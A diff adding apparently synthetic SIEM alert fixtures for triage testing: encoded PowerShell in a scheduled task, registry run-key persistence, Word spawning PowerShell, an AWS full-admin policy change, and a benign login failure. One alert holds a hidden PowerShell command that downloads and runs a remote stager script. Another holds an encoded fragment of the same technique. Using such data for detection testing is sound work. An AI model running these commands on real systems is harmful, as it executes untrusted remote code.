@@ -1,0 +1,42 @@
+[
+  {
+    "id": "alert-b04-016",
+    "@timestamp": "2024-11-18T08:33:41.000Z",
+    "rule": { "id": "92300", "level": 11, "description": "Scheduled task created with base64-encoded command arguments" },
+    "agent": { "name": "workstation-it-02", "ip": "192.168.1.102", "id": "009" },
+    "data": { "win.eventdata.taskName": "\\Microsoft\\Windows\\AppUpdate", "win.eventdata.commandLine": "cmd.exe /c powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8A", "win.eventdata.author": "SYSTEM" },
+    "full.log": "EventID 4698: Scheduled task \\Microsoft\\Windows\\AppUpdate created by SYSTEM with encoded PowerShell payload"
+  },
+  {
+    "id": "alert-b04-017",
+    "@timestamp": "2024-11-18T14:22:55.000Z",
+    "rule": { "id": "92050", "level": 8, "description": "Registry run key modification — potential persistence mechanism" },
+    "agent": { "name": "workstation-finance-03", "ip": "192.168.1.103", "id": "004" },
+    "data": { "win.eventdata.targetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater", "win.eventdata.details": "C:\\ProgramData\\update\\svchost32.exe", "win.eventdata.subjectUserName": "jdoe" },
+    "full.log": "EventID 13: Registry value HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater set to C:\\ProgramData\\update\\svchost32.exe by jdoe"
+  },
+  {
+    "id": "alert-b04-018",
+    "@timestamp": "2024-11-18T16:01:13.000Z",
+    "rule": { "id": "92150", "level": 12, "description": "Suspicious parent-child process chain: Word spawning PowerShell" },
+    "agent": { "name": "workstation-hr-07", "ip": "192.168.1.107", "id": "007" },
+    "data": { "win.eventdata.image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "win.eventdata.commandLine": "powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://45.33.32.156/stager.ps1')", "dstuser": "hsmith" },
+    "full.log": "Sysmon EventID 1: WINWORD.EXE spawned powershell.exe -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString(http://45.33.32.156/stager.ps1)"
+  },
+  {
+    "id": "alert-b04-019",
+    "@timestamp": "2024-11-18T22:14:07.000Z",
+    "rule": { "id": "99020", "level": 14, "description": "AWS IAM privilege escalation — role policy modification granting AdministratorAccess" },
+    "agent": { "name": "cloud-soc-aws", "ip": "10.0.0.1", "id": "030" },
+    "data": { "aws.userIdentity.arn": "arn:aws:iam::123456789:user/dev-user", "aws.eventName": "PutUserPolicy", "aws.requestParameters.policyDocument": "{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}", "aws.sourceIPAddress": "45.33.32.156", "aws.region": "ca-central-1" },
+    "full.log": "CloudTrail: PutUserPolicy by dev-user from 45.33.32.156 — policy grants Action=* Resource=* (full admin) in ca-central-1"
+  },
+  {
+    "id": "alert-b04-020",
+    "@timestamp": "2024-11-18T09:05:22.000Z",
+    "rule": { "id": "5503", "level": 5, "description": "User authentication failure" },
+    "agent": { "name": "web-server-01", "ip": "192.168.1.50", "id": "001" },
+    "data": { "srcip": "192.168.1.80", "dstuser": "jdoe", "authentication_method": "password", "failed_attempts": "2" },
+    "full.log": "PAM: Authentication failure for user jdoe from 192.168.1.80 (2 attempts) — likely normal mistyped password"
+  }
+]
